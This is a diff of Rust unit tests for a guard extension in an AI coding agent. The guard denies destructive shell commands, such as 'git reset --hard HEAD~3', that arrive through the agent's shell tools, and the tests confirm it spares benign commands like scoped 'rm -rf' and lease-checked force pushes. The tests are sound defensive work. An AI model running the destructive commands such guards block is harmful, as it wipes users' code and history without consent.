@@ -5299,8 +5797,19 @@ mod tests {
         }
 
         // Benign commands abstain (deny-only, never allow) — including the
-        // benchmark idiom the dd arm explicitly spares.
-        for command in ["cargo test", "dd if=/dev/zero of=/dev/null bs=1k count=1"] {
+        // benchmark idiom the dd arm explicitly spares, an absolute path that
+        // is not the root, and the lease-checked push (the bare substrings
+        // over-matched both).
+        let benign = [
+            "cargo test",
+            "dd if=/dev/zero of=/dev/null bs=1k count=1",
+            "rm -rf /tmp/scratch",
+            "rm -rf /home/me/proj/target/debug",
+            "git push --force-with-lease origin topic",
+            "git push --force-with-lease=refs/heads/main origin topic",
+            "rm -rf /tmp/build-cache && git push --force-with-lease origin topic",
+        ];
+        for command in benign {
             let out = rt.block_on(runner.emit(ExtensionEvent::ToolCall(ToolCallEvent {
                 id: "t".into(),
                 name: "exec_shell".into(),
@@ -5315,7 +5824,100 @@ mod tests {
                 out.outcome
             );
         }
+
+        // A raising guard abstains too (fail-open), so an abstention above
+        // must come from a decision: the closure itself returns a value for
+        // every command — a denial string, or unit.
+        let callback = m
+            .registrations()
+            .iter()
+            .find_map(|reg| match reg {
+                ScriptRegistration::Guard { callback } => Some(callback),
+                _ => None,
+            })
+            .expect("reject-templates registers a guard");
+        let engine = m.engine_for_loop(|_| {});
+        let ast = m.loop_ast();
+        let sweep = deny
+            .iter()
+            .map(|c| (c, true))
+            .chain(benign.iter().map(|c| (c, false)));
+        for (command, denies) in sweep {
+            let payload = event_to_dynamic(&ExtensionEvent::ToolCall(ToolCallEvent {
+                id: "t".into(),
+                name: "exec_shell".into(),
+                input: serde_json::json!({"command": command}),
+            }));
+            let ret = callback
+                .call::<rhai::Dynamic>(&engine, &ast, (payload,))
+                .unwrap_or_else(|err| panic!("`{command}` must not raise: {err}"));
+            assert_eq!(
+                ret.clone().try_cast::<String>().is_some(),
+                denies,
+                "`{command}` -> {ret}"
+            );
+        }
     }
+
+    /// reject-templates covers `task_shell_start` (the same shell under
+    /// another name) and abstains cleanly when there is no command to
+    /// inspect: `exec_shell_wait` carries a `task_id` only — reading its
+    /// `command` as `()` raised on every poll (fail-open, with an
+    /// error-level "mod guard never bound" log).
+    #[test]
+    fn reject_templates_covers_task_shell_start_and_abstains_without_a_command() {
+        let m = opt_in_mod("reject-templates");
+        let runner = crate::ExtensionRunner::new();
+        let rt = tokio::runtime::Runtime::new().unwrap();
+        rt.block_on(runner.load(&m)).expect("configure");
+        runner.bind_core(Arc::new(PerModCtx));
+
+        let out = rt.block_on(runner.emit(ExtensionEvent::ToolCall(ToolCallEvent {
+            id: "t".into(),
+            name: "task_shell_start".into(),
+            input: serde_json::json!({"command": "git reset --hard HEAD~3"}),
+        })));
+        assert!(
+            matches!(
+                out.outcome,
+                codesmith_agent::extension::HandlerOutcome::Block { .. }
+            ),
+            "task_shell_start must deny `git reset --hard`: {:?}",
+            out.outcome
+        );
+
+        // The guard closure itself: a call without a command returns a
+        // value. A raise is fail-open too, but it logs an error on every
+        // such call and points the user at the wrong cause.
+        let callback = m
+            .registrations()
+            .iter()
+            .find_map(|reg| match reg {
+                ScriptRegistration::Guard { callback } => Some(callback),
+                _ => None,
+            })
+            .expect("reject-templates registers a guard");
+        let engine = m.engine_for_loop(|_| {});
+        let ast = m.loop_ast();
+        for (name, input) in [
+            (
+                "exec_shell_wait",
+                serde_json::json!({"task_id": "t1", "timeout_ms": 1000}),
+            ),
+            ("exec_shell", serde_json::json!({})),
+        ] {
+            let payload = event_to_dynamic(&ExtensionEvent::ToolCall(ToolCallEvent {
+                id: "t".into(),
+                name: name.into(),
+                input,
+            }));
+            let ret = callback
+                .call::<rhai::Dynamic>(&engine, &ast, (payload,))
+                .unwrap_or_else(|err| panic!("`{name}` without a command must not raise: {err}"));
+            assert!(ret.is_unit(), "`{name}` without a command abstains: {ret}");
+        }
+    }
+
     // === coverage: reason payloads, transform seams, native error arms =======
 
     /// `SessionStart` / `ProjectTrust` payloads stamp their reason field
@@ -5550,6 +6152,55 @@ mod tests {
         }
     }
 
+    /// A transform that names neither `is_error` nor `success` keeps the
+    /// lane the event arrived in: a content-only rewrite over a soft
+    /// failure (`Ok` with `success: false`) used to come back as a hard
+    /// `Err`, dropping `canonical` and `metadata`.
+    #[test]
+    fn merge_transform_tool_result_content_only_keeps_a_soft_failure_soft() {
+        let mut original = ToolResult::error("soft");
+        original.metadata = Some(serde_json::json!({"exit_code": 1}));
+        let event = ExtensionEvent::ToolResult(ToolResultEvent {
+            id: "c1".into(),
+            name: "exec_shell".into(),
+            result: Ok(original),
+        });
+        let mut fields = rhai::Map::new();
+        fields.insert("content".into(), Dynamic::from("trimmed".to_string()));
+        match merge_transform(&event, &Dynamic::from(fields)) {
+            codesmith_agent::extension::HandlerOutcome::Transform(ExtensionEvent::ToolResult(
+                tr,
+            )) => {
+                let r = tr.result.expect("a soft failure stays on the ok lane");
+                assert_eq!(r.content, "trimmed");
+                assert!(!r.success);
+                assert_eq!(r.metadata, Some(serde_json::json!({"exit_code": 1})));
+            }
+            other => panic!("expected a ToolResult transform, got {other:?}"),
+        }
+
+        // An error original whose machine value alone is replaced keeps
+        // its variant instead of coming back as `ExecutionFailed`.
+        let err_event = ExtensionEvent::ToolResult(ToolResultEvent {
+            id: "c2".into(),
+            name: "read_file".into(),
+            result: Err(ToolError::Rejected {
+                message: "stale read".into(),
+            }),
+        });
+        let mut fields = rhai::Map::new();
+        fields.insert("canonical".into(), Dynamic::from(rhai::Map::new()));
+        match merge_transform(&err_event, &Dynamic::from(fields)) {
+            codesmith_agent::extension::HandlerOutcome::Transform(ExtensionEvent::ToolResult(
+                tr,
+            )) => {
+                let err = tr.result.expect_err("an error stays an error");
+                assert!(matches!(err, ToolError::Rejected { .. }), "{err:?}");
+            }
+            other => panic!("expected a ToolResult transform, got {other:?}"),
+        }
+    }
+
     /// The `now_ms` native answers, and `projection_state` reads hub state
     /// registered under this mod's id (the fold-state readback) — a
     /// missing key is a loud script error.
@@ -5600,8 +6251,10 @@ mod tests {
     }
 
     /// A fold closure that errors (script runtime error) or returns a
-    /// non-JSON value reports `Err` through the configure-built fold
-    /// adapter — the host's documented drop-the-projection input.
+    /// non-JSON value (a closure inside the returned map) reports `Err`
+    /// through the configure-built fold adapter — the host's documented
+    /// drop-the-projection input. Both projections start at their init, so
+    /// `None` after the fold is a drop, not a registration that never ran.
     #[test]
     fn message_projection_fold_error_paths() {
         let runner = crate::ExtensionRunner::new();
@@ -5613,7 +6266,7 @@ mod tests {
                 "fold-errors",
                 r#"
                     register_message_projection("errs", 0, |state, m| 1 / (m.role.len() - m.role.len()));
-                    register_message_projection("not_json", 0, |state, m| m.nonexistent);
+                    register_message_projection("not_json", 0, |state, m| #{ fn_value: || 0 });
                 "#,
             ),
             kv_for(&dir, "fold-errors"),
@@ -5631,10 +6284,17 @@ mod tests {
                 cache_control: None,
             }],
         };
-        // Both folds error; the hub's contract drops the projection (no
-        // panic, no state).
+        // Both are at their init before the fold…
+        assert_eq!(hub.state("fold-errors", "errs"), Some(serde_json::json!(0)));
+        assert_eq!(
+            hub.state("fold-errors", "not_json"),
+            Some(serde_json::json!(0))
+        );
+        // …and both folds error; the hub's contract drops the projection
+        // (no panic, no state).
         hub.fold_message(&msg);
         assert_eq!(hub.state("fold-errors", "errs"), None);
+        assert_eq!(hub.state("fold-errors", "not_json"), None);
     }
 
     /// Native registration validation arms fail the mod's load loudly:
